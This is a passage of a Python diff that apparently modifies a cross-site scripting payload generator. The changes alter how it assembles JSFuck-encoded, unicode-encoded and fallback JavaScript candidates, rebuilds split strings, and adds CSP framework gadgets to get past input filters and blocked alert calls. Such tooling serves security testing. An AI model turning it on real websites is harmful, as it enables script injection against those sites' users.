+            if required_ok(f, scores)
+        ]
+        if (alert_call_blocked or short_cap)
+        else []
+    )
     jsf_list = (
         [
             f
@@ -1541,31 +2057,34 @@ def compose(
         if alert_call_blocked
         else []
     )
+    tail_list = (fb_list + jsf_list) if short_cap else (jsf_list + fb_list)
 
     raw_hfuncs = [
         f
         for f in (
-            funcs
+            (fb_list if short_cap else [])
+            + funcs
             + np_funcs
             + encoded_funcs(kw_dict)
             + u_funcs(kw_dict)
             + u6_funcs(kw_dict)
             + ind_funcs
             + bf_list
-            + jsf_list
+            + tail_list
         )
         if required_ok(f, scores)
     ]
     raw_jfuncs = [
         f
         for f in (
-            funcs
+            (fb_list if short_cap else [])
+            + funcs
             + np_funcs
             + u_funcs(kw_dict)
             + u6_funcs(kw_dict)
             + ind_funcs
             + bf_list
-            + jsf_list
+            + tail_list
         )
         if required_ok(f, scores)
     ]
@@ -1581,7 +2100,15 @@ def compose(
                 for f in jsfuck_funcs(kw_dict, compact=True)
                 if required_ok(f, scores)
             ]
+            + fb_list
             + [f for f in _sink_fns(kw_dict) if required_ok(f, scores)]
+        )
+    elif state.rsplit and not deny and not any(
+        f in funcs for f in raw_hfuncs
+    ):
+        raw_hfuncs = (
+            _rebuild_all(state.rsplit, scores, kw_dict, state.slash_ok)
+            + raw_hfuncs
         )
     if not raw_jfuncs:
         raw_jfuncs = (
@@ -1591,7 +2118,15 @@ def compose(
                 for f in jsfuck_funcs(kw_dict, compact=True)
                 if required_ok(f, scores)
             ]
+            + fb_list
             + [f for f in _sink_fns(kw_dict) if required_ok(f, scores)]
+        )
+    elif state.rsplit and not deny and not any(
+        f in funcs for f in raw_jfuncs
+    ):
+        raw_jfuncs = (
+            _rebuild_all(state.rsplit, scores, kw_dict, state.slash_ok)
+            + raw_jfuncs
         )
 
     # Drop fns whose bodies depend on join operators the filter strips —
@@ -1643,6 +2178,8 @@ def compose(
         strategy = _CONTEXT_STRATEGIES.get(ctx)
         if strategy is not None:
             strategy(state)
+
+    _compose_csp_framework_gadgets(state)
 
     # Strict-format gate: the input validator discards any value that fails
     # its grammar before reflection, so candidates must themselves carry
